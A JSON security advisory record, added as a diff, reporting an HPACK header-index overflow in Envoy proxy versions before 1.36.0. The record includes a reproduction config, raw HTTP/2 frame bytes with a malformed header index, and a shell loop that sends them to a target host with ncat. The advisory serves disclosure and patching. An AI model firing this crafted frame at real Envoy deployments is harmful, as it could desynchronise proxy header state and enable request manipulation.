@@ -1,0 +1,39 @@
+{
+  "modified": "2026-12-23T16:56:50Z",
+  "published": "2026-12-23T16:56:50Z",
+  "schema_version": "1.5.0",
+  "id": "GHSA-52cx-m73j-92f5",
+  "details": "Reported by Ben Kallus \u003cbenjamin.p.kallus.gr@dartmouth.edu\u003e\r\n\r\n# Summary\r\n\r\nEnvoy interprets HPACK header indices modulo UINT32_MAX. This means,\r\nfor example, that the header index `(1 \u003c\u003c 32) + 1` is interpreted by\r\nEnvoy as equivalent to 1. QUICHE's varint decoder correctly checks\r\nthat decoding one of these varints does not overflow a u64, but\r\nsomething after that (either in QUICHE or Envoy) seems to be casting\r\nthe result to u32 without a check.\r\n\r\n# To Reproduce:\r\n\r\n1. Get Envoy. I'm building from source at commit\r\ncdf3dd3b6e1f0a1274f097bd7f43350927b93f93\r\n2. Use this config.yaml:\r\n```\r\nstatic_resources:\r\n  listeners:\r\n    address:\r\n      socket_address: { address: 0.0.0.0, port_value: 80 }\r\n    filter_chains:\r\n    - filters:\r\n      - name: envoy.filters.network.http_connection_manager\r\n        typed_config:\r\n          \"@type\":\r\n[type.googleapis.com/envoy.extensions.filters.network.http_connection_manager.v3.HttpConnectionManager](http://type.googleapis.com/envoy.extensions.filters.network.http_connection_manager.v3.HttpConnectionManager)\r\n          http_protocol_options:\r\n            accept_http_10: true\r\n            default_host_for_http_10: echo\r\n            enable_trailers: true\r\n            override_stream_error_on_invalid_http_message: true\r\n            allow_absolute_url: true\r\n          use_remote_address: true\r\n          stat_prefix: ingress_http\r\n          route_config:\r\n            virtual_hosts:\r\n            - name: local_service\r\n              domains: [\"*\"]\r\n              routes:\r\n              - match: { prefix: \"\" }\r\n                route: { cluster: the_cluster }\r\n          http_filters:\r\n          - name: envoy.filters.http.router\r\n            typed_config:\r\n              \"@type\":\r\n[type.googleapis.com/envoy.extensions.filters.http.router.v3.Router](http://type.googleapis.com/envoy.extensions.filters.http.router.v3.Router)\r\n  clusters:\r\n  - name: the_cluster\r\n    type: STRICT_DNS\r\n    typed_extension_protocol_options:\r\n      envoy.extensions.upstreams.http.v3.HttpProtocolOptions:\r\n        \"@type\":\r\n[type.googleapis.com/envoy.extensions.upstreams.http.v3.HttpProtocolOptions](http://type.googleapis.com/envoy.extensions.upstreams.http.v3.HttpProtocolOptions)\r\n        upstream_http_protocol_options:\r\n          auto_sni: true\r\n        common_http_protocol_options:\r\n          idle_timeout: 1s\r\n        explicit_http_config:\r\n          http2_protocol_options:\r\n            max_concurrent_streams: 100\r\n    load_assignment:\r\n      cluster_name: the_cluster\r\n      endpoints:\r\n      - lb_endpoints:\r\n        - endpoint:\r\n            address:\r\n              socket_address:\r\n                address: PROXY_BACKEND_PLACEHOLDER\r\n                port_value: 80\r\n```\r\n3. Change PROXY_BACKEND_PLACEHOLDER to somewhere valid, and take a\r\npcap of the outgoing side of Envoy.\r\n4. Do the HTTP/2 connection init song and dance. That is,\r\n    i. Send the `PRI * HTTP/2.0\\r\\n\\r\\nSM\\r\\n\\r\\n` preamble to Envoy.\r\n    ii. Send an empty SETTINGS frame\r\n(`\\x00\\x00\\x00\\x04\\x00\\x00\\x00\\x00\\x00`) to Envoy.\r\n    iii. Wait to receive a SETTINGS frame from Envoy.\r\n    iv. ACK it. (`\\x00\\x00\\x00\\x04\\x01\\x00\\x00\\x00\\x00`).\r\n5. Send to Envoy a HEADERS frame containing an HPACK field block with\r\na header index that would trigger the overflow. For example,\r\n`\\x00\\x00M\\x01\\x05\\x00\\x00\\x00\\x01\\x10\\x07:method\\x03GET\\x10\\x07:scheme\\x04http\\x10\\x05:path\\x01/\\x10\\n:authority\\x08envoy_h2\\x1f\\x82\\x80\\x80\\x80\\x80\\x80\\x80\\x80\\x80\\x01\\x08whatever`\r\nis a HEADERS frame that encodes the headers [(\":method\", \"GET\"),\r\n(\":scheme\", \"http\"), (\":path\", \"/\"), (\":authority\", \"haproxy_h2\"),\r\n(The header name with index 2**63 + 17 in the static+dynamic tables,\r\n\"whatever\")]\r\n6. Observe in the backend pcap that Envoy forwards a header with index\r\n17, indicating overflow.\r\n\r\nHere's an attempt to automate this process:\r\n```sh\r\nfor frame in 'PRI * HTTP/2.0\\r\\n\\r\\nSM\\r\\n\\r\\n'\r\n'\\x00\\x00\\x00\\x04\\x00\\x00\\x00\\x00\\x00'\r\n'\\x00\\x00\\x00\\x04\\x01\\x00\\x00\\x00\\x00'\r\n'\\x00\\x00M\\x01\\x05\\x00\\x00\\x00\\x01\\x10\\x07:method\\x03GET\\x10\\x07:scheme\\x04http\\x10\\x05:path\\x01/\\x10\\n:authority\\x08envoy_h2\\x1f\\x82\\x80\\x80\\x80\\x80\\x80\\x80\\x80\\x80\\x01\\x08whatever';\r\ndo\r\n    printf \"$frame\"\r\ndone | ncat YOUR_ENVOY_HOST 80\r\n```\r\n\r\nIn your pcap, you should see something like this go from Envoy to the backend:\r\n```\r\n\\x00\\x00\\x1e\\x04\\x00\\x00\\x00\\x00\\x00\\x00\\x01\\x00\\x00\\x10\\x00\\x00\\x02\\x00\\x00\\x00\\x00\\x00\\x03\\x00\\x00\\x00d\\x00\\x04\\x10\\x00\\x00\\x00\\x00\\x08\\x00\\x00\\x00\\x00\\x00\\x00\\x9a\\x01\\x05\\x00\\x00\\x00\\x01\\x82\\x86\\x84A\\x86-]\\xcf\\xea)\\xc5Q\\x86\\xf18\\xd2^\\xe5\\xb3@\\x8b\\xf2\\xb4\\xa7\\xb3\\xc0\\xec\\x90\\xb2-)\\xec\\x87\\x0b\\xa2\\\\/.\\x05\\xc5@\\x8d\\xf2\\xb4\\xa7\\xb3\\xc0\\xec\\x90\\xb2-]\\x87I\\xff\\x83\\x9d)\\xaf@\\x92\\xf2\\xb1j\\xee\\x7fK\\x17\\xcaKeC\\xa1a\\xc9%\\x85B?\\x87\\x0b\\xa2\\\\/.\\x05\\xc5@\\x89\\xf2\\xb5\\x85\\xediP\\x95\\x8d\\'\\x9ae\\x90\\xca\\xc8\\x88\\x15\\x9du\\x97\\x16hM\u003c\\xb4ehKF\\x17Y\\x08\\xdb\\x0bmG\\'@\\x96\\xf2\\xb1j\\xee\\x7fK\\x17\\xcde\"K\"\\xd6vY\u0026\\xa4\\xa7\\xb5+R\\x8f\\x84\\x0b`\\x00?\r\n```\r\nThis is Envoy's transformed version of the HEADERS frame (the last\r\nframe) we sent.\r\n\r\nThis is the forwarded HEADERS frame's payload (i.e., the field block):\r\n```\r\n\\x82\\x86\\x84A\\x86-]\\xcf\\xea)\\xc5Q\\x86\\xf18\\xd2^\\xe5\\xb3@\\x8b\\xf2\\xb4\\xa7\\xb3\\xc0\\xec\\x90\\xb2-)\\xec\\x87\\x0b\\xa2\\\\/.\\x05\\xc5@\\x8d\\xf2\\xb4\\xa7\\xb3\\xc0\\xec\\x90\\xb2-]\\x87I\\xff\\x83\\x9d)\\xaf@\\x92\\xf2\\xb1j\\xee\\x7fK\\x17\\xcaKeC\\xa1a\\xc9%\\x85B?\\x87\\x0b\\xa2\\\\/.\\x05\\xc5@\\x89\\xf2\\xb5\\x85\\xediP\\x95\\x8d\\'\\x9ae\\x90\\xca\\xc8\\x88\\x15\\x9du\\x97\\x16hM\u003c\\xb4ehKF\\x17Y\\x08\\xdb\\x0bmG\\'@\\x96\\xf2\\xb1j\\xee\\x7fK\\x17\\xcde\"K\"\\xd6vY\u0026\\xa4\\xa7\\xb5+R\\x8f\\x84\\x0b`\\x00?\r\n```\r\n\r\nDecoding this with HPACK, we find that the fifth header field in the\r\nblock is `Q\\x86\\xf18\\xd2^\\xe5\\xb3`, which is a field with index 17 and\r\nvalue \"whatever\" (compressed using the HPACK Huffman code),\r\ndemonstrating the overflow.\r\n\r\n# Impact\r\n\r\nThis could potentially be used as a primitive to desynchronize the\r\nstate of the dynamic table between Envoy and a peer, similar to\r\nCVE-2023-32731.\r\n\r\nLet me know if you need more details or are having trouble reproducing the bug.\r\n\r\n-Ben",
+  "affected": [
+    {
+      "package": {
+        "ecosystem": "DHI",
+        "name": "envoy-contrib",
+        "purl": "pkg:dhi/envoy-contrib"
+      },
+      "ranges": [
+        {
+          "type": "SEMVER",
+          "events": [
+            {
+              "introduced": "0"
+            },
+            {
+              "fixed": "1.36.0"
+            }
+          ]
+        }
+      ],
+      "database_specific": {
+        "source_ecosystem": "",
+        "source_package": "Envoy"
+      }
+    }
+  ],
+  "references": [
+    {
+      "type": "WEB",
+      "url": "https://github.com/envoyproxy/envoy/security/advisories/GHSA-52cx-m73j-92f5"
+    }
+  ]
+}
